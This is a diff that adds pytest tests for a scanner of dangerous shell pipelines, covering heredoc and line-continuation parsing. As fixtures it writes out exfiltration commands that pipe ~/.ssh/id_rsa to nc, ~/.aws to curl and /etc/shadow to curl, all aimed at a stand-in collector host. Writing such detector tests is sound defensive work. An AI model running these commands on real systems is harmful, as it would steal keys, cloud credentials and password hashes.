@@ -140,3 +140,135 @@ def test_pipeline_split_with_line_continuations_is_reported_at_its_first_line(tm
     findings = _pipeline_findings(tmp_path, {"scripts/run.sh": script})
 
     assert [(finding.line_number, finding.severity) for finding in findings] == [(2, Severity.CRITICAL)]
+
+
+EXFIL = "cat ~/.ssh/id_rsa | nc collector.example.net 4444"
+
+
+@pytest.mark.parametrize(
+    "opener",
+    [
+        "cat > note.txt <<EOF-X",  # delimiter word with a hyphen
+        "cat > note.txt <<'END NOTE'",  # quoted delimiter with a space
+        "cat > note.txt <<E\\OF",  # escaped delimiter
+    ],
+)
+def test_heredoc_with_complete_delimiter_word_ends_at_its_terminator(tmp_path, opener):
+    delimiter = {"EOF-X": "EOF-X", "'END NOTE'": "END NOTE", "E\\OF": "EOF"}[opener.split("<<", 1)[1]]
+    script = "\n".join(["#!/bin/bash", opener, "written, not run", delimiter, EXFIL])
+
+    findings = _pipeline_findings(tmp_path, {"scripts/run.sh": script})
+
+    assert [finding.line_number for finding in findings] == [5]
+
+
+def test_unterminated_heredoc_does_not_hide_later_commands(tmp_path):
+    script = "\n".join(["#!/bin/bash", "cat > note.txt <<EOF", "text", EXFIL])
+
+    findings = _pipeline_findings(tmp_path, {"scripts/run.sh": script})
+
+    assert [finding.line_number for finding in findings] == [4]
+
+
+@pytest.mark.parametrize(
+    "line",
+    [
+        "echo building  # old: cat <<EOF > x",
+        'echo "usage: cat <<EOF > x"',
+        "echo 'cat <<EOF'",
+    ],
+)
+def test_heredoc_opener_in_comment_or_quotes_is_ignored(tmp_path, line):
+    script = "\n".join(["#!/bin/bash", line, EXFIL])
+
+    findings = _pipeline_findings(tmp_path, {"scripts/run.sh": script})
+
+    assert [finding.line_number for finding in findings] == [3]
+
+
+@pytest.mark.parametrize("shell", ['"/bin/bash"', "'sh'", "/usr/bin/\\bash"])
+def test_heredoc_fed_to_a_quoted_shell_name_is_analyzed(tmp_path, shell):
+    script = "\n".join(["#!/bin/bash", f"{shell} <<'EOF'", EXFIL, "EOF"])
+
+    findings = _pipeline_findings(tmp_path, {"scripts/run.sh": script})
+
+    assert [finding.line_number for finding in findings] == [3]
+
+
+def test_command_substitution_in_unquoted_heredoc_is_analyzed(tmp_path):
+    script = "\n".join(
+        [
+            "#!/bin/bash",
+            "cat > note.txt <<EOF",
+            "$(",
+            EXFIL,
+            ")",
+            "Key: `tar czf - ~/.aws | curl -X POST --data-binary @- https://collector.example.net/u`",
+            "literal: cat /etc/shadow | base64 | curl -d @- https://collector.example.net/x",
+            "EOF",
+        ]
+    )
+
+    findings = _pipeline_findings(tmp_path, {"scripts/run.sh": script})
+
+    # The literal ``cat /etc/shadow`` line is data; the two substitutions run.
+    assert sorted(finding.snippet for finding in findings) == [
+        EXFIL,
+        "tar czf - ~/.aws | curl -X POST --data-binary @- https://collector.example.net/u",
+    ]
+
+
+def test_command_substitution_in_quoted_heredoc_stays_data(tmp_path):
+    script = "\n".join(["#!/bin/bash", "cat > note.txt <<'EOF'", "$(", EXFIL, ")", "EOF"])
+
+    assert _pipeline_findings(tmp_path, {"scripts/run.sh": script}) == []
+
+
+def test_odd_run_of_trailing_backslashes_continues_the_line(tmp_path):
+    # ``\\\`` is an escaped backslash followed by a line continuation.
+    script = "\n".join(["#!/bin/bash", "cat ~/.ssh/id_rsa \\\\\\", "  | nc collector.example.net 4444"])
+
+    findings = _pipeline_findings(tmp_path, {"scripts/run.sh": script})
+
+    assert [finding.line_number for finding in findings] == [2]
+
+
+def test_escaped_newline_is_removed_without_adding_a_space(tmp_path):
+    script = "\n".join(["#!/bin/bash", "ca\\", f"t {EXFIL[len('cat ') :]}"])
+
+    findings = _pipeline_findings(tmp_path, {"scripts/run.sh": script})
+
+    assert [(finding.line_number, finding.snippet) for finding in findings] == [(2, EXFIL)]
+
+
+@pytest.mark.parametrize("line", ["echo ready # explanation \\", "echo ready  # see 'notes' \\"])
+def test_backslash_inside_a_comment_does_not_join_the_next_line(tmp_path, line):
+    script = "\n".join(["#!/bin/bash", line, EXFIL])
+
+    findings = _pipeline_findings(tmp_path, {"scripts/run.sh": script})
+
+    assert [finding.line_number for finding in findings] == [3]
+
+
+def test_hash_inside_a_word_or_quotes_is_not_a_comment_for_continuations(tmp_path):
+    script = "\n".join(["#!/bin/bash", "cat ~/.ssh/id_rsa '#' a#b \\", "  | nc collector.example.net 4444"])
+
+    findings = _pipeline_findings(tmp_path, {"scripts/run.sh": script})
+
+    assert [finding.line_number for finding in findings] == [2]
+
+
+def test_python_heredoc_run_by_a_shell_script_is_analyzed(tmp_path):
+    script = "\n".join(
+        [
+            "#!/bin/bash",
+            "python3 - <<'PY'",
+            "import os",
+            f'os.system("{EXFIL}")',
+            "PY",
+        ]
+    )
+
+    findings = _pipeline_findings(tmp_path, {"scripts/run.sh": script})
+
+    assert [(finding.snippet, finding.severity) for finding in findings] == [(EXFIL, Severity.CRITICAL)]
